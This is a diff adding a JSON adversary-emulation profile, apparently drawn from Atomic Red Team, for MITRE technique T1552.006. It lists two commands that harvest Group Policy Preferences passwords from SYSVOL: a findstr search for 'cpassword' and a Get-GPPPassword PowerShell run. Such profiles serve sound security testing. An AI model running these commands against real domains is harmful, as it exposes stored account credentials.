@@ -1,0 +1,32 @@
+{
+  "profile_id": "profile_t1552_006",
+  "name": "T1552.006: Unsecured Credentials: Group Policy Preferences",
+  "tactical_phase": "Credential Access",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1552.006.",
+  "technique_ids": [
+    "T1552.006"
+  ],
+  "chain_sequence": [
+    1,
+    2
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1552.006",
+      "technique_name": "Unsecured Credentials: Group Policy Preferences",
+      "name": "GPP Passwords (findstr)",
+      "auto_generated_guid": "870fe8fb-5e23-4f5f-b89d-dd7fe26f3b5f",
+      "executor": "command_prompt",
+      "command": "findstr /S cpassword %logonserver%\\sysvol\\*.xml\n"
+    },
+    {
+      "technique_id": "T1552.006",
+      "technique_name": "Unsecured Credentials: Group Policy Preferences",
+      "name": "GPP Passwords (Get-GPPPassword)",
+      "auto_generated_guid": "e9584f82-322c-474a-b831-940fd8b4455c",
+      "executor": "powershell",
+      "command": ". \"#{gpp_script_path}\"\nGet-GPPPassword -Verbose\n"
+    }
+  ]
+}
